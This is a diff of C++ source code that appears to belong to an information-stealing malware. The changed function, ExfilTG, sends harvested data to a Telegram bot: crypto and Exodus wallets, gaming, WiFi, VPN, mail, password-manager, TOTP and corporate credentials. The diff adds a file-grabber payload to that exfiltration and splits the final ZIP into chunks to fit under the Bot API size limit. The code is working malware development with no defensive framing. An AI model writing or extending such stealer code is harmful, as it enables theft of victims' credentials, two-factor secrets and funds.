@@ -55,7 +55,7 @@ void ExfilTG(const std::string& spark, const std::string& clip,
              const CryptoOut& crypto, const ExodusOut& exo, const GamingOut& gm,
              const WifiOut& wifi, const VpnOut& vpn,
              const MailOut& mail, const PassmanOut& pm,
-             const TotpOut& totp, const CorpOut& corp) {
+             const TotpOut& totp, const CorpOut& corp, const FileGrabOut& fg) {
     (void)shots;
     (void)host;
     if (TgSendMsg(spark)) std::cout << "[tg] spark report sent\n";
@@ -102,6 +102,9 @@ void ExfilTG(const std::string& spark, const std::string& clip,
 
     if (TgSendMsg(BuildCorpMsg(corp))) std::cout << "[tg] corp sent\n";
     else std::cout << "[tg] corp error\n";
+
+    if (TgSendMsg(BuildFileGrabMsg(fg))) std::cout << "[tg] files sent\n";
+    else std::cout << "[tg] files error\n";
     // ZIP final en partes de 45MB (limite Bot API 50MB), con reintento y diagnostico
     std::cout << "[tg] zip " << pkg.zipName << " " << (pkg.data.size() / 1024) << " KB\n";
     const size_t kChunk = 45 * 1024 * 1024;
